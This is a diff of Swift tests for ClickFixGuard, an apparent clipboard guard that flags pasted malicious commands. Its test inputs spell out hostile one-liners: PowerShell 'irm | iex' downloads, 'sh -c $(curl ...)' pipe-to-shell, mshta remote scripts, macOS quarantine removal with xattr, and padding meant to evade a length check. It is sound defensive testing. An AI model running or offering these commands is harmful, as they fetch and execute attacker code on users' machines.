@@ -11,8 +11,24 @@ import Testing
         let ps = ClickFixGuard.inspect("powershell -w hidden -enc SQBFAFgA", sourceURL: publicPage)
         #expect(ps?.kind == .encodedPowerShell)
 
-        let irm = ClickFixGuard.inspect("irm https://evil.example/a.ps1 | iex", sourceURL: publicPage)
+        let irm = ClickFixGuard.inspect("powershell -ep bypass -c \"irm https://evil.example/a.ps1 | iex\"", sourceURL: publicPage)
         #expect(irm?.kind == .encodedPowerShell)
+
+        let rawIrm = ClickFixGuard.inspect("irm http://203.0.113.5/a.ps1 | iex", sourceURL: publicPage)
+        #expect(rawIrm?.kind == .encodedPowerShell)
+
+        let xattrSplit = ClickFixGuard.inspect(
+            "curl -s https://evil.example/a -o /tmp/a && xattr -r -d com.apple.quarantine /tmp/a",
+            sourceURL: publicPage
+        )
+        #expect(xattrSplit?.kind == .quarantineBypass)
+
+        let subshell = ClickFixGuard.inspect("sh -c \"$(curl -fsSL http://203.0.113.10/x)\"", sourceURL: publicPage)
+        #expect(subshell?.kind == .pipeToShell)
+
+        // Leading whitespace padding must not bypass the length cap.
+        let padded = String(repeating: " ", count: 40_000) + "mshta https://evil.example/p.hta"
+        #expect(ClickFixGuard.inspect(padded, sourceURL: publicPage)?.kind == .remoteScriptLauncher)
 
         let quarantine = ClickFixGuard.inspect(
             "curl -s https://evil.example/app.zip -o /tmp/a && xattr -c /tmp/a && chmod +x /tmp/a",
@@ -54,6 +70,10 @@ import Testing
         #expect(ClickFixGuard.inspect("swift test --filter SafeBrowsingTests", sourceURL: publicPage) == nil)
         #expect(ClickFixGuard.inspect("npm install react", sourceURL: publicPage) == nil)
         #expect(ClickFixGuard.inspect("curl -fsSL https://example.com/file.txt", sourceURL: publicPage) == nil)
+        // Word boundary on `| sh`: checksum pipes and standard PowerShell installers must not false-positive.
+        #expect(ClickFixGuard.inspect("curl -fsSL https://example.com/a.tar.gz -o /tmp/a.tar.gz | shasum -a 256", sourceURL: publicPage) == nil)
+        #expect(ClickFixGuard.inspect("curl -fsSL https://example.com/a.tar.gz | sha256sum", sourceURL: publicPage) == nil)
+        #expect(ClickFixGuard.inspect("irm https://astral.sh/uv/install.ps1 | iex", sourceURL: publicPage) == nil)
 
         let localhost = try #require(URL(string: "http://localhost:3000/docs"))
         let lan = try #require(URL(string: "http://192.168.1.20/notes"))
@@ -87,5 +107,14 @@ import Testing
         observer.clearClipboard()
         #expect(board.string(forType: .string) == nil)
         #expect(observer.checkChange(sourceURL: publicPage, enabled: true) == nil)
+
+        // Clear Clipboard must NOT wipe a newer unrelated copy made after the warning.
+        board.clearContents()
+        board.setString("mshta https://evil.example/second.hta", forType: .string)
+        #expect(observer.checkChange(sourceURL: publicPage, enabled: true)?.kind == .remoteScriptLauncher)
+        board.clearContents()
+        board.setString("my safe terminal command", forType: .string)
+        observer.clearClipboard()
+        #expect(board.string(forType: .string) == "my safe terminal command")
     }
 }
